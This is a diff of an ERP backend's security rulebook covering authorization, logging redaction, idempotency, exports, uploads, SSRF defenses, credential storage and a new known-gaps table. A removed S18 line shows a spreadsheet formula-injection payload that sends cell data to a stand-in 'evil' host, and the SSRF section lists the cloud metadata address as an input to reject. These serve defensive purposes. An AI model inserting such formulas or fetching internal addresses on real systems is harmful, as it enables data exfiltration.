@@ -3,7 +3,7 @@
 Implementation patterns (PASETO, `authenticate`, `requirePerm`, permission registry) live in
 the `backend-auth` skill. The review procedure lives in `backend-security-review`.
 `bun run check:security` (`scripts/check-security-quality.ts`) scans changed backend files for
-BSEC001–BSEC005 and requires a security evidence file.
+BSEC001–BSEC005 and requires a security evidence file. Known gaps: § Gaps at the end.
 
 ## S01 — Explicit authorization on every route (BSEC001)
 
@@ -27,23 +27,22 @@ supplierRoute.post(
   update → `*:update` or `*:write`; delete → `*:delete`; restore → `*:restore`; sensitive actions
   → their own key (S14). Follow the keys the module already has in the registry.
 - `requireSystem` (`src/middleware/system.ts`) limits a route to system positions.
-- Public routes live only in `src/modules/auth/` (login, refresh, logout) and `/health`.
-  Self-service routes under `modules/application/me/` scope every query to the token's account.
-- Exception, **authenticated-only**: a self-service handler under `modules/application/me/` has no
-  `requirePerm` (BSEC001 skips that folder). It reads or writes only rows of the token's account
-  (S05). Use it for "my profile", "change my password", "my address". Do not use it when a
-  permission key fits, or when the handler reaches another account's row.
-- Tests for the exception: 401 without a token; own-row scope (another account's id → 404). There
-  is no 403 test, because there is no permission.
-- Exception, **global lookup read**: the `GET /` list route of a master lookup that holds only
-  reference data (names, or the latest exchange rates) has no `requirePerm`. The list is global data that many screens read. The
-  routes are in `GLOBAL_LOOKUP_READ_ROUTES` of `scripts/check-security-quality.ts`: `master/unit`,
-  `master/unit-conversion`, `master/size`, `master/fg-category`, `master/rm-category`, `master/exchange-rate`, and `item/category`. `authenticate` and
+- Public routes: S24.
+
+This section owns the two S01 exceptions. Their tests: T02 (`testing.md`).
+
+- **Authenticated-only.** A self-service handler under `modules/application/me/` has no
+  `requirePerm` (BSEC001 skips that folder). It takes the account id from the token and reads or
+  writes only rows of that account (S05). Use it for "my profile", "change my password", "my
+  address". Do not use it when a permission key fits, or when the handler reaches another account's row.
+- **Global lookup read.** The `GET /` list route of a master lookup that holds only reference data
+  (names, or the latest exchange rates) has no `requirePerm`. The list is global data that many
+  screens read. The routes are in `GLOBAL_LOOKUP_READ_ROUTES` of `scripts/check-security-quality.ts`:
+  `master/unit`, `master/unit-conversion`, `master/size`, `master/fg-category`, `master/rm-category`,
+  `master/exchange-rate`, and `item/category`. `authenticate` and
   `requireActive` still apply. In a listed file, only the `.get("/", ...)` registration is exempt;
   `GET /:id` and every write keep their `requirePerm`. Add a route to the list only with an owner
   decision recorded in a plan.
-- Tests for the global lookup read: 401 without a token; 200 for a token without a permission and
-  `is_system: false`. There is no 403 test for the list.
 
 ## S02 — Activity log on every mutation (R002)
 
@@ -59,11 +58,14 @@ handlers); each entry carries its reason. Documents with history also write a ch
 Never log tokens, passwords, password hashes, the `Authorization` header, cookies, or API keys.
 Log ids, slugs, counts, and outcomes.
 
-`requestLogger` (`src/middleware/request.logger.ts`) logs the validated query and the JSON body
-of POST/PUT/PATCH requests. `src/lib/logger.ts` redacts every key that matches `SENSITIVE_KEY`
-(`password`, `token`, `secret`, `key`, `api_key`, `authorization`, `cookie`, `auth`,
-`credential`, `hash` as a prefix). A new secret field with another name (`pin`, `otp`) MUST be
-renamed to match, or the pattern MUST be extended in the same change. Never log a body yourself.
+`requestLogger` (`src/middleware/request.logger.ts`) logs the query and the JSON body of
+POST/PUT/PATCH requests. For a raw JSON reread, `mayReadRawBody` checks `Content-Length`
+against `RAW_BODY_LOG_MAX_BYTES` and skips HTTP 413 responses. `serializeLogValue` (`src/lib/logger.ts`) redacts a key
+when `isSensitiveKey` finds a word of `SENSITIVE_WORDS` in it. It stops at the nesting depth it inspects.
+
+Give a new secret field a name with a `SENSITIVE_WORDS` word, within that depth. Or extend
+`SENSITIVE_WORDS` in the same change (`pin`, `otp`). Otherwise list the route in `OMIT_BODY`
+(`src/app.ts`). Never log a body yourself.
 
 ## S04 — Secrets come from the environment
 
@@ -109,13 +111,12 @@ HSTS, CSP, `X-Frame-Options: DENY`, and `nosniff`; keep them.
 ## S08 — Supply chain
 
 CI installs with `bun install --frozen-lockfile`. After a dependency change, run `bun run check:audit`
-(`bun audit` with the ignores in `dependencies.md` → Audit ignores). Fix or document each advisory in the PR (G15).
+(`bun audit` with the ignores in `../dependencies.md` → Audit ignores). Fix or document each advisory in the PR (G15).
 
 ## Fraud and integrity (S09–S19)
 
-ERP holds stock, purchase orders, QC decisions, and money values. A staff member or an API client
-can try to read or change them. Each rule below closes one class of fraud or error. Every module
-README lists its own abuse cases; T11 turns each one into a test.
+ERP holds stock, purchase orders, QC decisions, and money values. Each rule below closes one
+class of fraud or error. Every module README lists its own abuse cases; T11 turns each one into a test.
 
 ## S09 — Tenant isolation: not applicable
 
@@ -125,20 +126,16 @@ rules inside one deployment use S05. A design that needs isolation is an open de
 
 ## S10 — Server-computed authority and money fields
 
-**Why.** A client sends `"status": "ORDERED"` on a PO draft, a lower `unit_price`, or another
-user's email as `created_by`. A server that stores what it receives lets the client approve its
-own order at its own price.
+Why: a client that sends `status`, a lower `unit_price`, or `created_by` must not approve its own order.
 
-**Pattern.** The Request schema carries ids or slugs, quantities, and user text. The service
-loads prices and rules from the database and sets the rest:
+The Request schema carries ids or slugs, quantities, and user text. The service loads prices and
+rules from the database and sets the rest:
 
 - `updated_by` / `created_by` = the token's email (`(c.get("user") as RequestUser).email`), passed
   as `actorEmail`.
-- Document numbers come from a locked sequence (`nextDocumentNumber`, `purchaseDocumentSequence`).
-- Status and condition transitions are set by the service ("The server sets GOOD → REJECT, the
-  actor, and the status").
-- Timestamps come from `@default(now())`/`@updatedAt`; `occurred_on` from the client is checked
-  against an allowed window.
+- Document numbers come from an atomic sequence (`nextStockDocumentNumber` in `src/lib/stock-document-number.ts`, `purchaseDocumentSequence`).
+- Status and condition transitions are set by the service.
+- Timestamps come from `@default(now())`/`@updatedAt`; a client `occurred_on` is checked against an allowed window.
 - Because `z.object` strips unknown keys, a computed field must not appear in the Request schema.
 
 **Test.** A request with an extra `status` or `created_by` stores the server value. A strict
@@ -146,11 +143,9 @@ schema (`.strict()`) returns 422.
 
 ## S11 — Idempotency keys for stock, money, and documents
 
-**Why.** The network drops the response of "post adjustment". The browser retries, or the user
-clicks twice. Without a key, stock moves twice.
+Why: a retry or a double click must not move stock twice.
 
-**Pattern** (`src/modules/application/inventory/fg/stock/reject/reject.service.ts`,
-`fg/stock/stock.service.ts`):
+Pattern (`src/modules/application/inventory/fg/stock/reject/reject.service.ts`, `fg/stock/stock.service.ts`):
 
 1. The Request schema has `idempotency_key: z.string().uuid()` (in the body, not a header).
 2. Scope = operation + actor: `` `${CREATE_SCOPE}:${actor.id}` ``. Another actor's key is a new request.
@@ -158,8 +153,10 @@ clicks twice. Without a key, stock moves twice.
    SHA-256 of the sorted fields).
 4. Replay check first: a row with the same scope and key → same hash returns the first result
    with `replayed: true`; another hash throws 409 `IDEMPOTENCY_CONFLICT`.
-5. In the transaction: take the document lock, check the replay again, then write the effect with
-   `idempotency_scope`, `idempotency_key`, `request_hash` on the effect row.
+5. In the transaction, check the replay again. When it finds a replay, return the first result.
+   Otherwise write the effect. The lock and re-check
+   order differs per operation: read the service you copy. The effect row carries
+   `idempotency_scope`, `idempotency_key`, and `request_hash`.
    `@@unique([idempotency_scope, idempotency_key])` is the final judge.
 6. A concurrent identical request that loses the unique race catches P2002 and returns the
    winner's result (`resolveConcurrent`).
@@ -167,9 +164,11 @@ clicks twice. Without a key, stock moves twice.
 ```ts
 const replay = await findReplay(prisma, scope, data.idempotency_key, requestHash);
 if (replay) return { document: replay, replayed: true };
+/* read-only pre-checks (date and period, item, location, balance): a request they refuse uses no number.
+   A race or a replay found after this call can still leave a gap in the sequence. */
+const documentNumber = await nextStockDocumentNumber("RJF");   // own statement, before the transaction
 try {
     const outcome = await prisma.$transaction(async (tx) => {
-        const documentNumber = await nextDocumentNumber(tx, "RJF");                 // lock
         const concurrent = await findReplay(tx, scope, data.idempotency_key, requestHash);
         if (concurrent) return { replay: concurrent };
         /* effect rows carry idempotency_scope, idempotency_key, request_hash */
@@ -183,10 +182,8 @@ try {
 
 ## S12 — Money and quantity invariants
 
-**Why.** A user enters quantity `-5`, so stock goes up on an issue. A float total drifts by a
-rupiah per line.
+Why: a negative quantity must not raise stock on an issue, and a float total must not drift.
 
-**Pattern.**
 - zod: `z.number().positive()` for quantities and amounts unless zero is valid.
 - Prisma `Decimal @db.Decimal(p, s)`; arithmetic with `Prisma.Decimal` methods, never `number` (D07).
 - Named `CHECK` constraints in the migration (`fg_stocks_qty_nonnegative_check`), mapped to a
@@ -198,11 +195,10 @@ unchanged; a direct SQL write that breaks a `CHECK` fails.
 
 ## S13 — Posted records are immutable
 
-**Why.** After a period closes, a staff member edits a stock movement to hide a missing unit, or
-deletes a reject document.
+Why: nobody edits or deletes a posted movement to hide a loss.
 
-**Pattern.** Stock movements, condition documents, receipts, approvals, and QC events have no
-update or delete path. A correction is a new row:
+Stock movements, condition documents, receipts, approvals, and QC events have no update or
+delete path. A correction is a new row:
 - `StockConditionDocument.reversal_of_id @unique` (one reversal per document) and status `REVERSED`;
 - `StockMovement.correction_of_id` for movement corrections;
 - `purchaseReceiptQuantityCorrection` with `reversal_of_id` for receipt corrections.
@@ -214,9 +210,8 @@ balance; a second reversal → 409; a posting outside the period window → 400.
 
 ## S14 — Separation of duties
 
-**Why.** A user approves their own handover. A role manager grants themselves "approve PO".
+Why: nobody approves their own handover or grants themselves a key.
 
-**Pattern.**
 - One permission key per sensitive action (`qc:handover:approve-qc`, `qc:handover:approve-rm`,
   `inventory:fg-stock:reverse-reject`, `system:account:assign`), never a generic `write`.
 - A required `reason` on reversals, corrections, and cancellations.
@@ -227,18 +222,22 @@ balance; a second reversal → 409; a posting outside the period window → 400.
   The actor's access is read from the database in the same transaction, never from token claims.
 - The change row holds `before` and `after` (`purchaseOrderChange`).
 
-**Test.** The creator decides their own document → 400 `QC_APPROVAL_ACTOR_INVALID` (handover). An actor
+**Test.** The rule: the creator decides their own document → 403 (H05). The QC handover
+approval answers 400 `QC_APPROVAL_ACTOR_INVALID` today (`approvalActorInvalid` in `qc.shared.ts`).
+That is its current contract. Change it to 403 only in an approved change to that approval contract. An actor
 without a key assigns a role that has it → 403. The change row has `before`, `after`, and `reason`.
 
 ## S15 — Rate limits and lockout
 
-**Why.** An attacker guesses passwords, or a script floods an expensive endpoint.
+Why: no password guessing, and no flood of an expensive endpoint.
 
-**Pattern** (`src/middleware/rate.limit.ts`, Redis sliding window):
+Pattern (`src/middleware/rate.limit.ts`, Redis sliding window):
 - A global limiter in `src/app.ts`: per account (from a valid access token) or per IP; temporary
-  block in production. It is off when `NODE_ENV=test`.
-- Login: attempts per email + IP and per IP in a 15-minute window (`auth.service.ts`,
-  `TooManyRequestsError`).
+  block in production.
+- Every `rateLimiter` use is off when `NODE_ENV=test`. The login attempt counter in
+  `auth.service.ts` still runs in tests.
+- Login: attempts per email + IP and per IP in a 15-minute window (`LOGIN_ATTEMPT_MAX`,
+  `LOGIN_IP_ATTEMPT_MAX` in `auth.service.ts`, `TooManyRequestsError`).
 - Refresh: its own limiter keyed by the refresh token's account.
 - Integration API: per client (`integration.routes.ts`, `INTEGRATION_RATE_LIMIT_PER_MIN`).
 - The client IP comes from `getConnInfo`, not from `X-Forwarded-For`.
@@ -256,37 +255,32 @@ state change. Design it with the user first.
 
 ## S17 — Audit records that cannot change
 
-**Why.** The activity log (`logging_activities`) is operational. Users with `activity_log:clean`
-can prune it, and a repeatable job wipes it on 1 January and 1 July (`src/queues/activity-log.processor.ts`).
-It does not prove who changed a posted record.
+Why: the activity log (`logging_activities`) is operational and can be pruned
+(`activity_log:clean`, the retention job in `src/queues/activity-log.processor.ts`).
 
-**Pattern.** Durable history lives in domain tables written in the same transaction as the change:
+Durable history lives in domain tables written in the same transaction as the change:
 `purchase_order_changes`, `rm_work_order_changes`, `qc_audit_events`, reversal and correction rows.
 - MUST NOT add an update or delete path to these tables.
 - Redact before you write `before`/`after`: no passwords, tokens, or file contents (S03).
 
 ## S18 — Exports
 
-**Why.** A staff member exports the full supplier list before leaving. Or a supplier name
-`=HYPERLINK("http://evil/?"&A1,"Klik")` runs as a formula when someone opens the CSV.
+Why: no bulk data theft, and no formula that runs when someone opens the CSV.
 
-**Pattern.**
 - Permission: the module's `*:read` key, or a dedicated `*:export` key when the module has one
   (`inventory:fg-issuance:export`).
 - Cap: `REPORT_MAX_ROWS = 50_000` (`@erp/shared/report/report.schema`), checked with `count()`
   before rendering (`assertReportSize`, `src/lib/table-report.ts`) → 400 with a filter hint.
 - Escaping: cells that start with `=`, `+`, `-`, `@`, tab, or CR get a `'` prefix
-  (`reportCsv` in `supplier.service.ts`). Known gap: the ExcelJS `exportCsv` path does not escape;
-  fix it when you touch an export.
+  (`reportCsv` in `supplier.service.ts`). Google Sheets writes go through `GoogleSheetsClient`,
+  which escapes each cell (`escapeSpreadsheetFormula`).
 - Report exports write `logActivity(c, "CREATE", "Report <module>: csv, scope=…")`.
 - Details: the `export-csv` skill.
 
 ## S19 — Uploads
 
-**Why.** A user uploads an HTML file named `scan.png`. The server serves it inline and the script
-steals a session.
+Why: an HTML file named `scan.png` must not run as a page.
 
-**Pattern.**
 - CSV import: `GetUploadedFile(c)` checks multipart, size (10 MB), and a MIME allowlist before
   reading.
 - Documents and images: `assertDocumentFile(buf, declaredMime, size)` (`src/lib/document-file.ts`)
@@ -300,81 +294,73 @@ steals a session.
 
 ## Identity, outbound calls, cost, surface (S20–S26)
 
-These rules cover the OWASP API Security Top 10 (2023) items that S01–S19 do not. Each rule
-states the target. Where ERP does not meet the target today, the rule names the gap. A change
-that touches the gap fixes it or records it in the review.
+These rules cover the OWASP API Security Top 10 (2023) items that S01–S19 do not. Where ERP
+does not meet the target today, § Gaps names it. A change that touches a gap fixes it or
+records it in the review.
 
 ## S20 — One identity per route group
 
-**Why.** An integration client that calls an application route, or a user token that works on
-the integration API, merges two identities. A route that reads a `role` from the body lets a
-user call functions they do not hold (OWASP API5).
+Why: a user token on the integration API, or a role from the body, merges two identities (API5).
 
-**Pattern.** Each group has one credential and one middleware:
+Each group has one credential and one middleware:
 - `/api/app/*`: `authenticate` (`src/middleware/auth.ts`) accepts only a PASETO access token.
-  `decryptAccess` rejects any token whose `type` is not `"access"` (`src/lib/paseto.ts:49`), so a
+  `decryptAccess` rejects any token whose `type` is not `"access"` (`src/lib/paseto.ts`), so a
   refresh token or an integration key is 401.
-- `/api/integration/v1/*`: `authenticateIntegration` (`src/middleware/integration-auth.ts:42`)
-  accepts only an `erp_<prefix>_<secret>` key (`src/lib/integration-key.ts:4`). A user token
+- `/api/integration/v1/*`: `authenticateIntegration` (`src/middleware/integration-auth.ts`)
+  accepts only an `erp_<prefix>_<secret>` key (`src/lib/integration-key.ts`). A user token
   does not match the key pattern, so it is 401 `INTEGRATION_UNAUTHORIZED`.
 - `/api/auth/refresh`: only a refresh token (`decryptRefresh`, `type: "refresh"`).
 - The actor, role, permissions, and `is_system` come from the verified credential. Never from a
   path, a header, or a body field (S10).
 
-**Test.** A user access token on an integration route → 401 (`src/test/integration/integration-auth.test.ts:42`).
-An integration key on one `/api/app/*` route → 401. A refresh token as the Bearer token on one
-`/api/app/*` route → 401. Gap: no route test covers the last two today (`paseto.test.ts` covers the
-`type` check only at unit level). Add both when a change touches `authenticate` or adds a route group.
+**Test.** A user access token on an integration route → 401 (`src/test/integration/integration-auth.test.ts`).
+An integration key on one `/api/app/*` route → 401 (`credential isolation` in
+`src/test/integration/catalog.routes.test.ts`). A refresh token as the Bearer token on one
+`/api/app/*` route → 401 (gap: § Gaps).
 
 ## S21 — No server-side request to a user-supplied URL (SSRF)
 
-**Why.** A setting or a job payload holds `http://169.254.169.254/` or an internal host. The API
-or the worker fetches it and leaks cloud credentials or internal data (OWASP API7).
+Why: a fetch of `http://169.254.169.254/` or an internal host leaks credentials (API7).
 
-**Current state.** ERP fetches only fixed hosts:
+Current outbound calls use fixed or deployment-configured hosts, plus one per-client URL:
 - BI exchange rates: a constant base URL; only the currency and dates go into the query string
-  (`src/modules/application/master/exchange-rate/exchange-rate.worker.ts:5`, `:15`).
+  (`buildRateUrl` in `src/modules/application/master/exchange-rate/exchange-rate.worker.ts`).
 - Google Sheets: the `googleapis` client; the spreadsheet id and tab name come from `env.ts`
-  (`src/modules/application/suppliers/sheet/sheet.service.ts:33`), never from a request.
-- S3: Bun `S3Client` with the bucket and endpoint from `env.ts` (`src/lib/s3.ts:5`).
+  (`src/modules/application/suppliers/sheet/sheet.service.ts`), never from a request.
+- S3: Bun `S3Client` with the bucket and endpoint from `env.ts` (`src/lib/s3.ts`).
   `presignUrl` signs a key that the server generated (`generateKey`, S19).
+- OIDC back-channel logout: `deliverBackchannelLogout` (`src/modules/oidc/queue/sso-session.service.ts`)
+  posts to the client's `sso_backchannel_logout_uri`. `isDeliverableUrl` and `checkDeliveryHost`
+  check the scheme, resolve the host, and refuse private addresses. `OIDC_BACKCHANNEL_ALLOWED_HOSTS`
+  allows named private hosts. Outside production, `isDeliverableUrl` also accepts `http` on `localhost`.
+It pins the checked address, sets a timeout, and never follows a redirect.
 
-**Pattern** (for the first feature that needs a user or setting URL): allow only `https` and a
-host allowlist. Resolve the host, then reject private, loopback, link-local, and metadata ranges
-on the resolved address. Disable redirects, or check each hop again. Set a timeout (C04) and a
-response size cap. Design it with the user first.
+**Pattern** for a new user or setting URL: allow only `https` and a host allowlist. Check the
+resolved address with `checkDeliveryHost`. Connect to that checked address, as
+`pinnedRequestOptions` does. Disable redirects. Set a timeout (C04) and a response size cap.
+Design it with the user first.
 
 **Test.** `http://127.0.0.1`, `http://169.254.169.254`, a host that resolves to `10.0.0.1`, and a
 redirect to an internal host are each rejected.
 
 ## S22 — Bounded cost per request (resource consumption)
 
-**Why.** One slow query, one huge array in a body, or one unindexed `contains` search on a large
-table holds pool connections. Then every user waits (OWASP API4).
+Why: one slow query or one huge body must not hold the pool for every user (API4).
 
-**Pattern (target).**
+Target:
 - Database: `statement_timeout` and `idle_in_transaction_session_timeout` on every API and
   worker connection, and a pool `connectionTimeoutMillis`. A job that needs longer sets
   `SET LOCAL statement_timeout` inside its transaction.
-- Request: the Hono `timeout(60000)` in `src/app.ts:76` stays on (504 after 60 s).
+- Request: the Hono `timeout(60000)` in `src/app.ts` stays on (504 after 60 s).
 - Lists: `take` has a hard maximum in the shared Query schema (D10). `GetPagination`
-  (`src/lib/utils/pagination.ts:1`) does not cap `take`; the schema must.
+  (`src/lib/utils/pagination.ts`) does not cap `take`; the schema must.
 - Bodies: `bodyLimit` on routes that read a large body (S06); auth routes cap at 16 KiB.
 - Request schemas: every array and string in `@erp/shared` has `.max()`.
 - Search: free-text search on a large table uses a `gin_trgm_ops` index
-  (`raw_materials_name_trgm_idx`, `prisma/schema.prisma:834`) or a prefix match.
-- `sanitizer` (`src/middleware/sanitizer.ts:5`) rejects a query value over 2,000 characters.
+  (`raw_materials_name_trgm_idx`, `prisma/schema.prisma`) or a prefix match.
+- `sanitizer` (`src/middleware/sanitizer.ts`) rejects a query value over 2,000 characters.
 
-**Gaps today.**
-- `src/config/prisma.ts:6` builds the `pg` pool with only `connectionString`: no
-  `statement_timeout`, no `idle_in_transaction_session_timeout`, no `connectionTimeoutMillis`.
-  The API and the worker share this file. A slow query runs until it ends.
-- The 60 s Hono timeout returns 504 but does not cancel the query. Some request-path interactive
-  transactions set `timeout: 120_000` (`exportCsv`, `forecast.service.ts:107`), longer than the request.
-- Not every shared `z.array` has `.max()`. Check each array in the change.
-
-Review flags a new unbounded query, array, or string. Fixing the pool gap is a separate task
-that needs the user's decision.
+Review flags a new unbounded query, array, or string.
 
 **Test.** A body with an array over the cap → 422 from `validate`. A body over a route
 `bodyLimit` → 413. A list with `take` over the maximum → 422. A query value over 2,000
@@ -382,26 +368,21 @@ characters → 400 `INVALID_INPUT`.
 
 ## S23 — Third-party responses are untrusted
 
-**Why.** The BI service returns an unexpected shape, a huge body, or a wrong rate. Trusting it
-stores a wrong exchange rate that later prices purchase orders (OWASP API10).
+Why: a wrong BI rate must not price purchase orders (API10).
 
-**Pattern.** Parse the response into a known shape and validate it. Set a timeout (C04) and cap
-the body size. Re-check a value that changes money or status before you store it.
-
-**Current state.** `parseLatestSellRate` checks the XML shape and keeps only finite, positive
-rates (`exchange-rate.worker.ts:33`). Gaps: `fetch(url)` at `exchange-rate.worker.ts:63` has no
-`AbortSignal.timeout` (C04) and no body size cap; no range check against the last stored rate.
-`readRange` (`src/lib/google-sheets.ts:21`) casts the sheet values to `string[][]` without a
-check. Validate each sheet row with a schema before it changes a record.
+Parse the response into a known shape. Validate it. Set a timeout (C04). Cap the body size. Re-check a value that changes money or status before you store it. Example:
+`parseLatestSellRate` keeps only finite, positive rates; the fetch has `AbortSignal.timeout`
+and a body cap (`BI_MAX_RESPONSE_BYTES`). Validate each sheet row with a schema before it changes a record.
 
 ## S24 — Known deployed surface
 
-**Why.** A debug route, an open documentation route, or a job board in production gives an
-attacker a map or a control panel (OWASP API9).
+Why: a debug route or an open job board gives an attacker a map or a control panel (API9).
 
-**Pattern.**
-- Public routes are only `/health` (`src/app.ts:92`) and the routes in `src/modules/auth/`.
-  Every other route sits under `authenticate` or `authenticateIntegration`.
+- Public routes are only `/health` (`src/app.ts`), the routes in `src/modules/auth/`, and the
+  OIDC provider under `/api/oidc` (`src/modules/oidc/oidc.routes.ts`, ADR 0006). Discovery and
+  JWKS are public by design. The token endpoint checks the client credentials. The logout
+  endpoint checks the signed `id_token_hint`. Every other route sits under `authenticate` or
+  `authenticateIntegration`.
 - The API serves no documentation, debug, or job-board route. The integration OpenAPI document is
   a committed file (`docs/integration/openapi.v1.json`, written by
   `bun run --cwd apps/api integration:openapi`), not a route. The Postman collection is a file
@@ -410,25 +391,22 @@ attacker a map or a control panel (OWASP API9).
   `integration.routes.ts` updates the generator in the same change.
 
 **Test.** `src/test/integration/openapi.test.ts` checks that the committed document matches the
-generator and lists the catalog and outlet stock operations. Gap: no test compares the
-registered integration routes with the document. Review checks it by hand.
+generator and lists the catalog and outlet stock operations.
 
 ## S25 — Credential storage
 
-**Why.** A leaked table of plain or fast-hashed passwords gives the attacker every account. A
-session that survives a password change keeps a thief logged in (OWASP API2).
+Why: a leaked table of fast-hashed passwords, or a session that survives a password change, gives away accounts (API2).
 
-**Pattern.**
-- Passwords: `hashPassword` uses argon2id through `Bun.password` (`src/lib/password.ts:2`).
+- Passwords: `hashPassword` uses argon2id through `Bun.password` (`src/lib/password.ts`).
   Login verifies a dummy hash for an unknown account, so timing does not reveal it
-  (`auth.service.ts:96`).
+  (`login` in `auth.service.ts`).
 - Integration keys: only the SHA-256 hash of a 256-bit random secret is stored
-  (`src/lib/integration-key.ts:11`). The lookup is by hash; revoked and expired keys fail.
+  (`src/lib/integration-key.ts`). The lookup is by hash; revoked and expired keys fail.
 - Refresh tokens: PASETO v3.local; the `refresh_tokens` row holds the `jti`, family, and expiry.
   Each refresh rotates the row in one transaction; a reused token revokes the family
-  (`auth.service.ts:174`).
-- Revocation: a password reset (`user.service.ts:255`), a password change
-  (`me.service.ts:64`), and a role change (`account.service.ts:71`) revoke the account's refresh
+  (`auth.service.ts`).
+- Revocation: a password reset (`user.service.ts`), a password change
+  (`me.service.ts`), and a role change (`account.service.ts`) revoke the account's refresh
   tokens.
 - Never compare a password, token, or key with `===` on the secret.
 
@@ -439,33 +417,44 @@ transaction. It writes `accounts.sessions_revoked_at` from the Postgres clock. `
 A token with `iat` at or before that time, or of a dead family, gets 401. `requireActive`
 (`src/middleware/active.ts`) blocks a suspended account on every request.
 
-**Known limit.** A Role (Jabatan) permission edit ends SSO sessions but revokes no ERP access
-token. The token keeps the permissions it was issued with until `ACCESS_TOKEN_TTL_SEC` (default
-900 s). A change that needs instant permission loss is an open decision.
-
 **Test.** After a password change, the old refresh token → 401. A reused refresh token revokes
 its family. A revoked integration key → 401.
 
 ## S26 — No injection into logs, headers, or redirects
 
-**Why.** A name with a newline forges a log line. A CR or LF in a header value splits the
-response. A user-controlled redirect sends a user to a phishing page.
+Why: a newline forges a log line, CR or LF splits a response, and an open redirect phishes.
 
-**Pattern.**
 - Put user values in winston metadata (`logger.info("Supplier created", { slug })`), never in
   the message string. Production uses `winston.format.json()` (`src/lib/logger.ts`), which
   escapes control characters in every field. The development format prints the message as is.
-- `requestLogger` (`src/middleware/request.logger.ts:24`) puts only the method, path, status,
+- `requestLogger` (`src/middleware/request.logger.ts`) puts only the method, path, status,
   and duration in the message; the query and body go to metadata and pass the redaction.
 - Header values come from code constants or validated values. `Content-Disposition` file names
   are built from fixed text, `Date.now()`, or validated numbers (`csvResponse` callers), or are
-  encoded with `encodeURIComponent` (`reject.service.ts:442`). Never put raw user text in a header.
-- The API sends no redirect today. A new redirect goes only to a fixed path or an allowlisted
-  origin. The web app checks `next` itself (FS04).
-- `requestId` (`src/middleware/request.ts:4`) echoes a client `x-request-id` without a format
+  encoded with `encodeURIComponent` (`getAttachmentDownload` in `reject.service.ts`). Never put raw user text in a header.
+- The only API redirect is the OIDC logout 302 (`logout.controller.ts`). `redirectTarget` in
+  `logout.service.ts` accepts a `post_logout_redirect_uri` only on the origin of the client's
+  `sso_launch_url`. When it returns `null`, `endSessionByHint` uses `loginUrl()`. A new redirect goes only to a fixed
+  path or an allowlisted origin. The web app checks `next` itself (FS04).
+- `requestId` (`src/middleware/request.ts`) echoes a client `x-request-id` without a format
   check. Treat the request id in logs as client data, not as proof.
 
 **Test.** A body field `"A\nINFO forged"` produces one JSON log line in the production format.
+
+## Gaps
+
+Known places where ERP does not meet a rule today. A change that touches one fixes it or records it in the review.
+
+| Rule | Gap | Fix trigger |
+|---|---|---|
+| S18 | The ExcelJS `exportCsv` path does not escape formula cells | Fix it when you touch any export |
+| S20 | No route test sends a refresh token as the Bearer token to `/api/app/*`; `paseto.test.ts` checks `type` only at unit level | Add it when a change touches `authenticate` or adds a route group |
+| S22 | `src/config/prisma.ts` builds the `pg` pool with only `connectionString`: no `statement_timeout`, `idle_in_transaction_session_timeout`, or `connectionTimeoutMillis` (API and worker share it) | A separate task with the user's decision |
+| S22 | The 60 s Hono timeout returns 504 but does not cancel the query. Some request-path transactions set `timeout: 120_000` (`exportCsv`, `forecast.service.ts`) | A change that touches it fixes it or records it |
+| S22 | Not every shared `z.array` has `.max()` | Check each array in the change |
+| S23 | No range check of a new exchange rate against the last stored rate. `readRange` (`src/lib/google-sheets.ts`) casts sheet values to `string[][]` without a check | A change that touches either gap fixes it or records it |
+| S24 | No test compares the registered integration routes with the OpenAPI document | Review checks it by hand |
+| S25 | A Role (Jabatan) permission edit ends SSO sessions but revokes no ERP access token; the token keeps its permissions until `ACCESS_TOKEN_TTL_SEC` (default 900 s). Instant loss is an open decision | An approved design |
 
 ## Other checks for the security review
 
@@ -474,5 +463,3 @@ response. A user-controlled redirect sends a user to a phishing page.
 - Redis keys are built from validated ids, never raw input; the import cache key holds the owner.
 - Password hashing and credential storage: S25. Rate limits for credential endpoints: S15.
 - Outbound calls and third-party data: S21, S23, C04.
-- Google Sheets writes use `valueInputOption: "USER_ENTERED"`, so a cell value that starts with
-  `=` becomes a formula in the sheet. Escape user text before a sheet write (S18).
